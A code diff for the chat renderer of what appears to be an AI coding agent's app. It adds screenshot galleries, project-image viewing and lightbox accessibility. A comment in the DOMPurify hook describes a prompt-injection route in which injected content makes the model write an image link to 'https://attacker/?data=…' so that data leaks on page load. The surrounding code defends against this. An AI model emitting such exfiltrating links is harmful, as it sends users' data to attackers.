@@ -65,25 +65,156 @@ function contextMax() { const id = $('#modelSel')?.value; return S.info?.models.
 
 // ---------- markdown ----------
 marked.use({ gfm: true, breaks: false });
+const PROJECT_IMAGE = /\.(?:png|jpe?g|gif|webp)$/i;
+const IMAGE_DATA = /^data:image\/(?:png|jpe?g|gif|webp);base64,/i;
+function projectImagePath(value) {
+  let file = String(value || '').trim();
+  if (/^file:\/\/\//i.test(file)) {
+    file = file.slice('file://'.length).replace(/^\/(?=[a-z]:\/)/i, '');
+  } else if (/^(?:[a-z][a-z\d+.-]*:|[\\/]{2})/i.test(file) && !/^[a-z]:[\\/]/i.test(file)) {
+    return '';
+  }
+  try { file = decodeURIComponent(file); } catch { return ''; }
+  return PROJECT_IMAGE.test(file) ? file.replace(/\\/g, '/') : '';
+}
 // A picture in an answer must never load by itself: a prompt injection (a web page or file the agent read)
 // could make the model write ![](https://attacker/?data=…) and the window would send that data out on
-// load. Web images become a plain link the user can open on purpose; data: images (screenshots) stay.
+// load. Only raster data and images read through the project's local file API can show inline.
 DOMPurify.addHook('uponSanitizeElement', (node, data) => {
+  if (data.tagName === 'a') {
+    const file = projectImagePath(node.getAttribute('href'));
+    if (file) node.setAttribute('data-project-image', file);
+    return;
+  }
   if (data.tagName !== 'img') return;
   const src = node.getAttribute('src') || '';
-  if (/^data:image\/(?:png|jpe?g|gif|webp);base64,/i.test(src)) return;
+  if (IMAGE_DATA.test(src)) return;
   const a = document.createElement('a');
-  a.textContent = `[image: ${node.getAttribute('alt') || src.replace(/^https?:\/\//i, '').slice(0, 60)}]`;
+  const file = projectImagePath(src);
+  const caption = node.getAttribute('alt') || (file ? baseName(file) : src.replace(/^https?:\/\//i, '').slice(0, 60));
+  a.textContent = file ? caption : `[image: ${caption}]`;
   if (/^https?:\/\//i.test(src)) {
     a.setAttribute('href', src);
     a.setAttribute('rel', 'noopener noreferrer');
+  } else if (file) {
+    a.setAttribute('data-project-image', file);
+    a.setAttribute('data-image-embed', 'true');
   }
   node.replaceWith(a);
 });
-function renderMd(el, text, final) {
+
+function imagePhase(label) {
+  if (/^(?:before\b|আগে)/i.test(label || '')) return 'before';
+  if (/^(?:after\b|পরে)/i.test(label || '')) return 'after';
+  return '';
+}
+
+function screenshotGallery(entries) {
+  const gallery = h('div', 'chat-screenshot-gallery');
+  const paired = entries.length === 2 && new Set(entries.map(({ caption }) => imagePhase(caption))).size === 2 && entries.every(({ caption }) => imagePhase(caption));
+  if (paired) gallery.classList.add('is-comparison');
+  for (const entry of entries) {
+    const card = h('figure', 'chat-screenshot-card');
+    const open = h('button', 'chat-screenshot-open');
+    open.type = 'button';
+    open.setAttribute('aria-label', `View ${entry.caption}`);
+    open.disabled = true;
+    const img = h('img');
+    img.alt = entry.caption;
+    img.hidden = true;
+    const status = h('span', 'chat-screenshot-status', 'Loading image…');
+    img.onload = () => { img.hidden = false; status.hidden = true; open.disabled = false; };
+    img.onerror = () => { status.textContent = 'Image could not be displayed.'; };
+    open.onclick = (event) => { event.stopPropagation(); openImageLightbox(img, open); };
+    open.append(img, status);
+    card.append(open, h('figcaption', '', entry.caption));
+    gallery.appendChild(card);
+    if (entry.src) img.src = entry.src;
+    else entry.load().then(({ src, error }) => {
+      if (src) img.src = src;
+      else status.textContent = error || 'Image could not be displayed.';
+    });
+  }
+  return gallery;
+}
+
+function rememberScreenshot(v, label, source) {
+  const src = `data:${source?.media_type};base64,${source?.data || ''}`;
+  if (label && source?.data && IMAGE_DATA.test(src)) (v.turnScreenshots ||= []).push({ caption: label, src });
+}
+
+function appendTurnScreenshots(v) {
+  const shots = v.turnScreenshots || [];
+  v.turnScreenshots = [];
+  if (!shots.length) return;
+  const screens = new Map();
+  const unpaired = [];
+  for (const shot of shots) {
+    const phase = imagePhase(shot.caption);
+    if (!phase) { unpaired.push(shot); continue; }
+    const key = shot.caption.replace(/^(?:before|after|আগে|পরে)\s*[:–—-]?\s*/i, '').toLowerCase();
+    const pair = screens.get(key) || {};
+    if (pair[phase]) unpaired.push(pair[phase]);
+    pair[phase] = shot;
+    screens.set(key, pair);
+  }
+  for (const { before, after } of screens.values()) {
+    if (before && after) place(v, screenshotGallery([before, after]));
+    else unpaired.push(before || after);
+  }
+  if (unpaired.length) place(v, screenshotGallery(unpaired));
+}
+
+async function loadProjectImage(root, file) {
+  try { return await api.readProjectImage(root, file); }
+  catch { return { error: 'Could not read this project image.' }; }
+}
+
+async function openProjectImage(root, file, caption, trigger) {
+  const { src, error } = await loadProjectImage(root, file);
+  if (!src) { toast(error || 'Image could not be displayed.'); return; }
+  const img = h('img');
+  img.src = src;
+  img.alt = caption || baseName(file);
+  openImageLightbox(img, trigger);
+}
+
+function groupMarkdownImages(el, root) {
+  let run = [];
+  const flush = () => {
+    if (!run.length) return;
+    const entries = run.flatMap((p) => Array.from(p.children, (node) => {
+      const file = node.dataset.projectImage;
+      return file ? { caption: node.textContent.trim() || baseName(file), load: () => loadProjectImage(root, file) }
+        : { caption: node.alt || 'Screenshot', src: node.getAttribute('src') };
+    }));
+    run[0].replaceWith(screenshotGallery(entries));
+    for (const p of run.slice(1)) p.remove();
+    run = [];
+  };
+  for (const node of [...el.children]) {
+    if (node.matches('p') && node.children.length && [...node.childNodes].every((child) =>
+      child.nodeType === Node.TEXT_NODE ? !child.textContent.trim() : child.matches?.('a[data-project-image][data-image-embed], img[src^="data:image/"]'))) run.push(node);
+    else flush();
+  }
+  flush();
+}
+
+function renderMd(el, text, final, project = S.project) {
   el.innerHTML = DOMPurify.sanitize(marked.parse(text || ''));
+  if (final) groupMarkdownImages(el, project);
   el.querySelectorAll('a').forEach((a) => {
     const href = a.getAttribute('href') || '';
+    const imageFile = a.dataset.projectImage;
+    if (imageFile) {
+      a.href = '#';
+      a.title = `View ${imageFile}`;
+      a.onclick = (event) => {
+        event.preventDefault();
+        openProjectImage(project, imageFile, a.textContent.trim(), a);
+      };
+      return;
+    }
     if (/^file:\/\//i.test(href)) {
       const cleanPath = decodeURIComponent(href.replace(/^file:\/\/\/?/i, '')).replace(/#L(\d+)(?:-L\d+)?$/i, ':$1');
       const m = cleanPath.match(/^(.*?)(?::(\d+))?$/);
@@ -143,17 +274,19 @@ function renderMd(el, text, final) {
     if (c.closest('pre')) return;
     const raw = c.textContent.trim();
     const m = raw.match(/^([\w./\\-]+\.[\w-]+)(?::(\d+))?$/);
-    if (m && S.project && (m[1].includes('/') || m[1].includes('\\') || FILE_EXT.test(m[1]))) {
+    const imageFile = m && projectImagePath(m[1]);
+    if (m && project && (imageFile || m[1].includes('/') || m[1].includes('\\') || FILE_EXT.test(m[1]))) {
       const extMatch = m[1].match(/\.([a-z0-9]+)$/i);
       const rawExt = extMatch ? extMatch[1].toUpperCase().slice(0, 4) : 'FILE';
       const ext = rawExt === 'JSON' ? '{}' : rawExt;
       c.classList.add('md-file-ref');
       c.dataset.ext = ext;
       c.style.cursor = 'pointer';
-      c.title = `Open ${raw} in editor`;
+      c.title = imageFile ? `View ${imageFile}` : `Open ${raw} in editor`;
       c.tabIndex = 0;
       c.setAttribute('role', 'link');
-      const openRef = () => Editor.openFile(m[1], Number(m[2]) || 0);
+      if (imageFile) c.setAttribute('aria-label', raw);
+      const openRef = () => imageFile ? openProjectImage(project, imageFile, baseName(imageFile), c) : Editor.openFile(m[1], Number(m[2]) || 0);
       c.onclick = openRef;
       c.onkeydown = (e) => { if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); openRef(); } };
     }
@@ -502,6 +635,7 @@ function renderHistory(v) {
   v.el.innerHTML = '';
   v.tools.clear();
   v.turnVerification = null;
+  v.turnScreenshots = [];
   const d = v.data;
   const turnAt = new Map(d.turns.map((t, i) => [t.msgIndex, i]));
   const renderMsgs = (msgs, live) => {
@@ -510,7 +644,8 @@ function renderHistory(v) {
       if (m._summaryAck) return;
       if (m.role === 'user') {
         const blocks = typeof m.content === 'string' ? [{ type: 'text', text: m.content }] : m.content;
-        const texts = blocks.filter((b) => b.type === 'text');
+        const toolResult = blocks.some((b) => b.type === 'tool_result');
+        const texts = blocks.filter((b) => b.type === 'text' && !b._toolImage && !(toolResult && /^(?:\[Screenshot described by a vision model|\[an image read earlier was removed|\(The model in use cannot see images|\(The screenshot could not be described:)/.test(b.text)));
         const imgs = blocks.filter((b) => b.type === 'image' && !b._toolImage);
         const shots = blocks.filter((b) => b.type === 'image' && b._toolImage);
         if (shots.length && v.lastCard) v.lastCard.setImages(shots);
@@ -522,7 +657,10 @@ function renderHistory(v) {
           const note = /^\[DROPs (plan|evidence check|completion guard|completion audit)\]/.exec(t.text);
           if (note) continue;
           const steer = t.text.startsWith('[User steering] ');
-          if (!steer) v.turnVerification = null;
+          if (!steer) {
+            appendTurnScreenshots(v);
+            v.turnVerification = null;
+          }
           if (!steer && v.histWrapUp) { place(v, wrapUpCard(v, v.histWrapUp, false)); v.histWrapUp = null; }
           appendUser(v, steer ? t.text.slice(16) : t.text, live && !steer ? turnAt.get(mi) : null, imgs, steer ? 'Steered mid-run' : null);
           group = null;
@@ -536,13 +674,14 @@ function renderHistory(v) {
           if (b.text.startsWith('[DROPs] The previous turn ended without an answer')) { place(v, noticeEl('info', 'The previous turn ended without an answer')); continue; }
           if (b.text.startsWith(STOPPED_BY_ERROR)) { place(v, noticeEl('alert', 'Stopped by an error: ' + b.text.slice(STOPPED_BY_ERROR.length).trim())); continue; }
           if (b.text.trim() === '(no response)') { group.appendChild(emptyResponseEl(v)); continue; }
-          const md = h('div', 'md'); renderMd(md, b.text, true); group.appendChild(md);
+          const md = h('div', 'md'); renderMd(md, b.text, true, d.projectDir); group.appendChild(md);
         } else if (b.type === 'thinking' && b.thinking) stepsHost(group).appendChild(thinkingEl(b.thinking, false));
         else if (b.type === 'tool_use') {
           if (b.name === 'todo_write') continue;
           if (b.name === 'mark_chapter') { place(v, chapterEl(b.id, String(b.input?.title || 'Chapter'), String(b.input?.summary || ''))); group = null; continue; }
           if (b.name === 'wrap_up') { v.histWrapUp = { recap: String(b.input?.recap || ''), ask: String(b.input?.ask || ''), options: (b.input?.options || []).slice(0, 3) }; continue; }
           const meta = d.toolMeta[b.id] || { status: 'done', input: b.input };
+          if (meta.screenshot) rememberScreenshot(v, meta.screenshot.label, meta.screenshot.source);
           const c = toolCard(v, b.id, b.name, group);
           v.lastCard = c;
           c.setSummary(meta.summary || summarize(b.name, b.input));
@@ -568,7 +707,7 @@ function renderHistory(v) {
   };
   if (d.archive?.length) renderMsgs(d.archive, false);
   renderMsgs(d.messages, true);
-  if (!v.busy) turnEvidenceChips(v);
+  if (!v.busy) { appendTurnScreenshots(v); turnEvidenceChips(v); }
   // The last turn's next-step box stays usable after a reload.
   if (v.histWrapUp) { place(v, wrapUpCard(v, v.histWrapUp, !v.busy)); v.histWrapUp = null; }
   if (d.messages.length) maybePlanCta(v);
@@ -648,10 +787,12 @@ async function copyImageElement(imgEl) {
   }
 }
 
-function openImageLightbox(imgEl) {
-  $('.img-lightbox')?.remove();
+function openImageLightbox(imgEl, trigger) {
+  const previous = $('.img-lightbox');
+  previous?.querySelector('.img-lightbox-close')?.click();
   const box = h('div', 'img-lightbox');
   box.setAttribute('role', 'dialog');
+  box.setAttribute('aria-modal', 'true');
   box.setAttribute('aria-label', 'Image preview');
   const full = h('img');
   full.src = imgEl.src;
@@ -661,23 +802,24 @@ function openImageLightbox(imgEl) {
   copyBtn.type = 'button';
   copyBtn.innerHTML = `${icon('copy', 'xs')} Copy image`;
   copyBtn.onclick = () => copyImageElement(full);
-  const closeBtn = h('button', 'btn ghost sm');
+  const closeBtn = h('button', 'btn ghost sm img-lightbox-close');
   closeBtn.type = 'button';
   closeBtn.textContent = 'Close';
-  const close = () => { box.remove(); document.removeEventListener('keydown', onEsc, true); };
+  const close = () => { box.remove(); document.removeEventListener('keydown', onEsc, true); release(); };
   const onEsc = (e) => { if (e.key === 'Escape') { e.stopPropagation(); close(); } };
   closeBtn.onclick = close;
   box.onclick = (e) => { if (e.target === box) close(); };
   bar.append(copyBtn, closeBtn);
   box.append(full, bar);
   document.body.appendChild(box);
+  const release = trapFocus(box, trigger);
   document.addEventListener('keydown', onEsc, true);
 }
 
 // Delegated click handler for images inside assistant markdown/tool outputs + reliable Ctrl+C copy in chat.
 document.addEventListener('click', (e) => {
   const img = (/** @type {Element} */ (e.target))?.closest?.('#threads .tool-shots img, #threads .md img');
-  if (img) openImageLightbox(img);
+  if (img && !img.closest('.chat-screenshot-open')) openImageLightbox(img);
 });
 document.addEventListener('keydown', (e) => {
   if ((e.ctrlKey || e.metaKey) && !e.shiftKey && !e.altKey && e.key.toLowerCase() === 'c') {
@@ -912,7 +1054,7 @@ function toolCard(v, id, name, parent) {
       meta.textContent = `${steps.childElementCount} steps`;
       body.scrollTop = body.scrollHeight;
     },
-    setReport: (text) => { body.querySelector('.report')?.remove(); const r = h('div', 'report md'); renderMd(r, text, true); body.appendChild(r); },
+    setReport: (text) => { body.querySelector('.report')?.remove(); const r = h('div', 'report md'); renderMd(r, text, true, v.data.projectDir); body.appendChild(r); },
   };
   v.tools.set(id, c);
   return c;
@@ -942,6 +1084,7 @@ function onEvent(ev) {
     case 'turn-start': {
       v.browserAction = null;
       v.turnVerification = null;
+      v.turnScreenshots = [];
       v.group = null;
       v._docCards = new Map();
       v.lastTurnIndex = ev.turnIndex;
@@ -1028,7 +1171,7 @@ function onEvent(ev) {
       if (!r.pending) {
         r.pending = true;
         const wait = Math.min(400, Math.max(0, (r.text.length - 4000) / 50)) - (performance.now() - (r.renderedAt || 0));
-        const draw = () => requestAnimationFrame(() => { r.pending = false; r.renderedAt = performance.now(); if (r.el.classList.contains('cursor')) renderMd(r.el, r.text, false); autoScroll(v); });
+        const draw = () => requestAnimationFrame(() => { r.pending = false; r.renderedAt = performance.now(); if (r.el.classList.contains('cursor')) renderMd(r.el, r.text, false, v.data.projectDir); autoScroll(v); });
         if (wait > 0) setTimeout(draw, wait); else draw();
       }
       break;
@@ -1055,7 +1198,7 @@ function onEvent(ev) {
     case 'input-delta': { const r = v.blocks.get(ev.index); if (!r) break; r.text += ev.partial; if (r.card && r.type === 'tool_use') r.card.liveInput(ev.partial); break; }
     case 'block-stop': {
       const r = v.blocks.get(ev.index); if (!r) break;
-      if (r.type === 'text') { r.el.classList.remove('cursor'); renderMd(r.el, r.text, true); }
+      if (r.type === 'text') { r.el.classList.remove('cursor'); renderMd(r.el, r.text, true, v.data.projectDir); }
       else if (r.type === 'thinking') {
         r.el.classList.remove('is-live');
         setThinkInfo(r.el, r.text, Math.round((Date.now() - (r.started || Date.now())) / 1000));
@@ -1161,6 +1304,7 @@ function onEvent(ev) {
       else c.setOutput(ev.output);
       if (ev.sources) c.setSources(ev.sources);
       if (ev.images) c.setImages(ev.images);
+      if (ev.screenshotLabel) rememberScreenshot(v, ev.screenshotLabel, ev.images?.[0]?.source);
       if (ev.diff && ev.ok) Editor.reloadFile(ev.diff.path);
       if (ev.checkpointId && ev.ok && typeof api?.checkpointsRestore === 'function') {
         const undoBtn = h('button', 'btn ghost sm tool-cp-undo');
@@ -1442,6 +1586,7 @@ function onEvent(ev) {
       // Finished while you were looking at another session: mark it unread in the sidebar.
       if (S.current !== v.id) (S.unread ||= new Set()).add(v.id);
       v.waiting.clear();
+      appendTurnScreenshots(v);
       if (!ev.quiet) {
         const spent = v.data.usage.cost - v.turnStartCost;
         const f = h('div', 'turn-footer');
